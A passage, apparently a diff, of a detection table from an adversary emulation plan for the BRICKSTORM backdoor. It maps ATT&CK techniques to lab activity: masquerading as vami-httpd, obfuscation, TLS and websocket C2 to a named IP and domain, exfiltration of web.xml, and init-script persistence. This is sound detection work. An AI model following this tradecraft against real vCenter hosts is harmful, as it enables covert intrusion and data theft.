+| Command and Control | T1071.001 | Application Layer Protocol: Web Protocols | Linux | `vami-httpd` sends an HTTPS request to `86.109.99.106:443/api` (`johnhammondmemoirs.net`). | Critical | Mid | BRICKSTORM sends initial handshake to C2 over HTTPS. | vcenter.islasorna.org (192.168.122.66) | root | [ConnectSocket](../Resources/brickstorm/wssotp/comms/comms.go#L75-L147) | [5], [6]
+| Command and Control | T1573.002 | Encrypted Channel: Asymmetric Cryptography | Linux | `vami-httpd` communicates with `86.109.99.106:443` (`johnhammondmemoirs.net`) over TLS. | High | Mid | BRICKSTORM communicates with C2 over TLS. | vcenter.islasorna.org (192.168.122.66) | root | [ConnectSocket](../Resources/brickstorm/wssotp/comms/comms.go#L75-L147) | [5], [6]
+| Command and Control | T1071.001 | Application Layer Protocol: Web Protocols | Linux | `vami-httpd` upgrades TLS connection to a secure websocket connection. | High | Mid | BRICKSTORM switches to a secure websocket connection to C2 | vcenter.islasorna.org (192.168.122.66) | root | [ConnectSocket](../Resources/brickstorm/wssotp/comms/comms.go#L75-L147) | [3], [5]
+| Command and Control | T1572 | Protocol Tunneling | Linux | `vami-httpd` tunnels TLS within the websocket connection to `86.109.99.106:443`. | High | Mid | BRICKSTORM tunnels TLS within its websocket connection to the C2 server. | vcenter.islasorna.org (192.168.122.66) | root | [ConnectSocket](../Resources/brickstorm/wssotp/comms/comms.go#L75-L147) | [5]
+| Command and Control | T1572 | Protocol Tunneling | Linux | `vami-httpd` tunnels TLS traffic within additional TLS traffic. | High | Mid | BRICKSTORM tunnels TLS traffic within additional TLS traffic. | vcenter.islasorna.org (192.168.122.66) | root | [ConnectSocket](../Resources/brickstorm/wssotp/comms/comms.go#L75-L147) | [5]
+| Discovery | T1083 | File and Directory Discovery | Linux | `vami-httpd` enumerates the `/var/lib/sso/webapps/ROOT/WEB-INF/` directory | Low | Late | BRICKSTORM enumerates the `/var/lib/sso/webapps/ROOT/WEB-INF/` directory | vcenter.islasorna.org (192.168.122.66) | root | [ListDir](../Resources/brickstorm/wssotp/pkg/webserver/webserver.go#L84-L115) | [1], [4], [5], [6]
+| Collection | T1005 | Data from Local System | Linux | `vami-httpd` collects and exfiltrates `/var/lib/sso/webapps/ROOT/WEB-INF/web.xml` file. | Critical | Late | BRICKSTORM collects and exfiltrates the `/var/lib/sso/webapps/ROOT/WEB-INF/web.xml` file | vcenter.islasorna.org (192.168.122.66) | root | [GetFile](../Resources/brickstorm/wssotp/pkg/webserver/webserver.go#L130-L168) | [1], [4], [5], [6]
+| Exfiltration | T1041 | Exfiltration Over C2 Channel | Linux | `vami-httpd` exfiltrates `/var/lib/sso/webapps/ROOT/WEB-INF/web.xml`. | Critical | Late | BRICKSTORM exfiltrates the `/var/lib/sso/webapps/ROOT/WEB-INF/web.xml` file | vcenter.islasorna.org (192.168.122.66) | root | [GetFile](../Resources/brickstorm/wssotp/pkg/webserver/webserver.go#L130-L168) | [1], [4], [5], [6]
+| Persistence | T1037 | Boot or Logon Initialization Scripts | Linux | `vami-httpd` edits the `/opt/vmware/etc/init.d/vami-lighttp` initialization script to add itself to it | Critical | Late | BRICKSTORM adds itself to the `/opt/vmware/etc/init.d/vami-lighttp` initialization script | vcenter.islasorna.org (192.168.122.66) | root | [RunShellCommand](../Resources/brickstorm/wssotp/pkg/exec/exec.go#L21-L28) | [4]">
+<div class="table-wrapper scrollbar overflow-hidden">
+<table class="comfortable">
+<thead>
+<tr>
+<th>Tactic</th>
+<th>Technique ID</th>
+<th>Technique Name</th>
+<th>Platform</th>
+<th>Detection Criteria</th>
+<th>Category</th>
+<th>Stage</th>
+<th>Red Team Activity</th>
+<th>Hosts</th>
+<th>Users</th>
+<th>Source Code Links</th>
+<th>Relevant CTI Reports</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Command and Control</td>
+<td>T1105</td>
+<td>Ingress Tool Transfer</td>
+<td>Linux</td>
+<td><code translate="no" v-pre>indoraptorevolved</code> is written to <code translate="no" v-pre>/home/pludlow/thinclient_drives/GUACFS/IndoraptorEvolved</code></td>
+<td>High</td>
+<td>Mid</td>
+<td>Adversary ingresses <code translate="no" v-pre>IndoraptorEvolved</code> to Linux workstation at <code translate="no" v-pre>/home/pludlow/thinclient_drives/GUACFS/IndoraptorEvolved</code></td>
+<td>gigano (10.23.4.104), diplo (10.23.2.103)</td>
+<td>pludlow</td>
+<td>-</td>
+<td>-</td>
+</tr>
+<tr>
+<td>Lateral Movement</td>
+<td>T1570</td>
+<td>Lateral Tool Transfer</td>
+<td>Linux</td>
+<td>BRICKSTORM backdoor written to <code translate="no" v-pre>/etc/sysconfig/vami-httpd</code> on <code translate="no" v-pre>vcenter.islasorna.org (192.168.122.66)</code> through SCP</td>
+<td>Critical</td>
+<td>Mid</td>
+<td>Adversary transfers BRICKSTORM to <code translate="no" v-pre>vcenter.islasorna.org (192.168.122.66)</code> through SCP</td>
+<td>bronto (10.23.3.102), vcenter.islasorna.org (192.168.122.66), gigano (10.23.4.104)</td>
+<td>root, root</td>
+<td>-</td>
+<td><a href="https://www.crowdstrike.com/en-us/blog/warp-panda-cloud-threats/" class="outbound" target="_blank"><span>2</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://cloud.google.com/blog/topics/threat-intelligence/ivanti-post-exploitation-lateral-movement" class="outbound" target="_blank"><span>3</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://cloud.google.com/blog/topics/threat-intelligence/brickstorm-espionage-campaign" class="outbound" target="_blank"><span>4</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Defense Evasion</td>
+<td>T1036.004</td>
+<td>Masquerading: Masquerade Task or Service</td>
+<td>Linux</td>
+<td>BRICKSTORM masquerades as legitimate vCenter process <code translate="no" v-pre>vami-httpd</code>.</td>
+<td>High</td>
+<td>Mid</td>
+<td>Adversary names BRICKSTORM after a legitimate vCenter process <code translate="no" v-pre>vami-httpd</code>.</td>
+<td>vcenter.islasorna.org (192.168.122.66)</td>
+<td>root</td>
+<td>-</td>
+<td><a href="https://www.cisa.gov/news-events/analysis-reports/ar25-338a" class="outbound" target="_blank"><span>1</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://www.crowdstrike.com/en-us/blog/warp-panda-cloud-threats/" class="outbound" target="_blank"><span>2</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://cloud.google.com/blog/topics/threat-intelligence/brickstorm-espionage-campaign" class="outbound" target="_blank"><span>4</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Defense Evasion</td>
+<td>T1027</td>
+<td>Obfuscated Files or Information</td>
+<td>Linux</td>
+<td><code translate="no" v-pre>vami-httpd</code> is an obfuscated Golang executable.</td>
+<td>High</td>
+<td>Mid</td>
+<td>Adversary obfuscates <code translate="no" v-pre>vami-httpd</code> using Garble.</td>
+<td>vcenter.islasorna.org (192.168.122.66)</td>
+<td>root</td>
+<td>-</td>
+<td><a href="https://cloud.google.com/blog/topics/threat-intelligence/brickstorm-espionage-campaign" class="outbound" target="_blank"><span>4</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://www.picussecurity.com/resource/blog/brickstorm-malware-unc5221-targets-tech-and-legal-sectors-in-the-united-states" class="outbound" target="_blank"><span>6</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Defense Evasion</td>
+<td>T1678</td>
+<td>Delay Execution</td>
+<td>Linux</td>
+<td><code translate="no" v-pre>vami-httpd</code> delays execution by sleeping.</td>
+<td>High</td>
+<td>Mid</td>
+<td>BRICKSTORM delays execution prior to connecting to C2 server <code translate="no" v-pre>johnhammondmemoirs.net</code></td>
+<td>vcenter.islasorna.org (192.168.122.66)</td>
+<td>root</td>
+<td><a href="../../resources/brickstorm/main.go#L28">delay execution</a></td>
+<td><a href="https://cloud.google.com/blog/topics/threat-intelligence/brickstorm-espionage-campaign" class="outbound" target="_blank"><span>4</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://www.picussecurity.com/resource/blog/brickstorm-malware-unc5221-targets-tech-and-legal-sectors-in-the-united-states" class="outbound" target="_blank"><span>6</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Persistence</td>
+<td>T1543</td>
+<td>Create or Modify System Process</td>
+<td>Linux</td>
+<td><code translate="no" v-pre>vami-httpd</code> creates a new child process that takes over for the parent when not running in intended state</td>
+<td>High</td>
+<td>Mid</td>
+<td>BRICKSTORM creates a new child process that takes over for the parent when not running in intended state</td>
+<td>vcenter.islasorna.org (192.168.122.66)</td>
+<td>root</td>
+<td><a href="../../resources/brickstorm/main.go#L58-L116">main_startNew</a></td>
+<td><a href="https://www.cisa.gov/news-events/analysis-reports/ar25-338a" class="outbound" target="_blank"><span>1</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Defense Evasion</td>
+<td>T1070.010</td>
+<td>Indicator Removal: Relocate Malware</td>
+<td>Linux</td>
+<td><code translate="no" v-pre>vami-httpd</code> copies self to a different directory if not running in intended state</td>
+<td>High</td>
+<td>Mid</td>
+<td>BRICKSTORM copies self to a different directory if not running in intended state</td>
+<td>vcenter.islasorna.org (192.168.122.66)</td>
+<td>root</td>
+<td><a href="../../resources/brickstorm/main.go#L58-L116">main_startNew</a>, <a href="../../resources/brickstorm/util/util.go#L21-L55">CopySelf</a></td>
+<td><a href="https://www.cisa.gov/news-events/analysis-reports/ar25-338a" class="outbound" target="_blank"><span>1</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://cloud.google.com/blog/topics/threat-intelligence/ivanti-post-exploitation-lateral-movement" class="outbound" target="_blank"><span>3</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Command and Control</td>
+<td>T1071.001</td>
+<td>Application Layer Protocol: Web Protocols</td>
+<td>Linux</td>
+<td><code translate="no" v-pre>vami-httpd</code> sends an HTTPS request to <code translate="no" v-pre>86.109.99.106:443/api</code> (<code translate="no" v-pre>johnhammondmemoirs.net</code>).</td>
+<td>Critical</td>
+<td>Mid</td>
+<td>BRICKSTORM sends initial handshake to C2 over HTTPS.</td>
+<td>vcenter.islasorna.org (192.168.122.66)</td>
+<td>root</td>
+<td><a href="../../resources/brickstorm/wssotp/comms/comms.go#L75-L147">ConnectSocket</a></td>
+<td><a href="https://blog.nviso.eu/wp-content/uploads/2025/04/NVISO-BRICKSTORM-Report.pdf" class="outbound" target="_blank"><span>5</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://www.picussecurity.com/resource/blog/brickstorm-malware-unc5221-targets-tech-and-legal-sectors-in-the-united-states" class="outbound" target="_blank"><span>6</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Command and Control</td>
+<td>T1573.002</td>
+<td>Encrypted Channel: Asymmetric Cryptography</td>
+<td>Linux</td>
+<td><code translate="no" v-pre>vami-httpd</code> communicates with <code translate="no" v-pre>86.109.99.106:443</code> (<code translate="no" v-pre>johnhammondmemoirs.net</code>) over TLS.</td>
+<td>High</td>
+<td>Mid</td>
+<td>BRICKSTORM communicates with C2 over TLS.</td>
+<td>vcenter.islasorna.org (192.168.122.66)</td>
+<td>root</td>
+<td><a href="../../resources/brickstorm/wssotp/comms/comms.go#L75-L147">ConnectSocket</a></td>
+<td><a href="https://blog.nviso.eu/wp-content/uploads/2025/04/NVISO-BRICKSTORM-Report.pdf" class="outbound" target="_blank"><span>5</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://www.picussecurity.com/resource/blog/brickstorm-malware-unc5221-targets-tech-and-legal-sectors-in-the-united-states" class="outbound" target="_blank"><span>6</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Command and Control</td>
+<td>T1071.001</td>
+<td>Application Layer Protocol: Web Protocols</td>
+<td>Linux</td>
+<td><code translate="no" v-pre>vami-httpd</code> upgrades TLS connection to a secure websocket connection.</td>
+<td>High</td>
+<td>Mid</td>
+<td>BRICKSTORM switches to a secure websocket connection to C2</td>
+<td>vcenter.islasorna.org (192.168.122.66)</td>
+<td>root</td>
+<td><a href="../../resources/brickstorm/wssotp/comms/comms.go#L75-L147">ConnectSocket</a></td>
+<td><a href="https://cloud.google.com/blog/topics/threat-intelligence/ivanti-post-exploitation-lateral-movement" class="outbound" target="_blank"><span>3</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a>, <a href="https://blog.nviso.eu/wp-content/uploads/2025/04/NVISO-BRICKSTORM-Report.pdf" class="outbound" target="_blank"><span>5</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Command and Control</td>
+<td>T1572</td>
+<td>Protocol Tunneling</td>
+<td>Linux</td>
+<td><code translate="no" v-pre>vami-httpd</code> tunnels TLS within the websocket connection to <code translate="no" v-pre>86.109.99.106:443</code>.</td>
+<td>High</td>
+<td>Mid</td>
+<td>BRICKSTORM tunnels TLS within its websocket connection to the C2 server.</td>
+<td>vcenter.islasorna.org (192.168.122.66)</td>
+<td>root</td>
+<td><a href="../../resources/brickstorm/wssotp/comms/comms.go#L75-L147">ConnectSocket</a></td>
+<td><a href="https://blog.nviso.eu/wp-content/uploads/2025/04/NVISO-BRICKSTORM-Report.pdf" class="outbound" target="_blank"><span>5</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></td>
+</tr>
+<tr>
+<td>Command and Control</td>
+<td>T1572</td>
+<td>Protocol Tunneling</td>
+<td>Linux</td>
+<td><code translate="no" v-pre>vami-httpd</code> tunnels TLS traffic within additional TLS traffic.</td>
+<td>High</td>
+<td>Mid</td>
+<td>BRICKSTORM tunnels TLS traffic within additional TLS traffic.</td>
+<td>vcenter.islasorna.org (192.168.122.66)</td>
+<td>root</td>
+<td><a href="../../resources/brickstorm/wssotp/comms/comms.go#L75-L147">ConnectSocket</a></td>
